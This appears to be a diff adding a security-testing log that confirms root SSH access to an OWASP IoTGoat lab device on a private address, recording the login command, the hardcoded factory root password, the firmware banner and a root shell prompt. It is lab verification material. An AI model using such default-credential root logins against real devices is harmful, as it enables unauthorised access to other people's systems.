@@ -1,0 +1,29 @@
+=== Live Dynamic Verification: Interactive SSH Root Login ===
+Command: ssh -oHostKeyAlgorithms=+ssh-rsa root@192.168.116.129
+Target: 192.168.116.129:22 (Dropbear SSH 2017.75)
+Authentication: Password (iotgoathardcodedpassword)
+--------------------------------------------------------------------------------
+PS ...> ssh -oHostKeyAlgorithms=+ssh-rsa root@192.168.116.129
+root@192.168.116.129's password: 
+
+BusyBox v1.28.4 () built-in shell (ash)
+
+                                                           .--,\\__         
+ ██████╗ ██╗    ██╗ █████╗ ███████╗██████╗                  `-.    a`-.__    
+██╔═══██╗██║    ██║██╔══██╗██╔════╝██╔══██╗                   |         ')   
+██║   ██║██║ █╗ ██║███████║███████╗██████╔╝                  / \ _.-'-,`;    
+██║   ██║██║███╗██║██╔══██║╚════██║██╔═══╝                  /     |   { /    
+╚██████╔╝╚███╔███╔╝██║  ██║███████║██║                      /     |   { /    
+ ╚═════╝  ╚══╝╚══╝ ╚═╝  ╚═╝╚══════╝╚═╝            ..-"``~"-'      ;    )     
+                                           ╦┌─┐╔╦╗╔═╗┌─┐┌─┐┌┬┐   ;'    `     
+                                           ║│ │ ║ ║ ╦│ │├─┤ │   ;'    `      
+                                           ╩└─┘ ╩ ╚═╝└─┘┴ ┴ ┴  ;'    `       
+ ------------------------------------------------------------ ;'             
+ GitHub: https://github.com/OWASP/IoTGoat                                                
+ ------------------------------------------------------------   
+
+root@IoTGoat:~# 
+================================================================================
+Evaluation: Confirmed live interactive SSH authentication using factory root credentials.
+Host Key Negotiation: -oHostKeyAlgorithms=+ssh-rsa required due to legacy Dropbear 2017.75 host key.
+
